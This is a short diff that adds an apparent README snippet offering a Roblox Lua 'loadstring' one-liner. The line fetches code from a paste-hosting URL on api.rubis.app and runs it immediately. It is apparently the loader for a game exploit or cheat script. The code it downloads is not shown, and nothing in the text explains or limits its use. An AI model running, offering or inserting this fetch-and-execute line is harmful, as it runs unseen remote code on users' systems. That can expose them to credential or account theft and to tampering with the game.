@@ -1,0 +1,4 @@
+✅ Lua loadstring:
+```lua
+loadstring(game:HttpGet("https://api.rubis.app/v2/scrap/jAdpdwti70IGbysT/raw"))()
+```
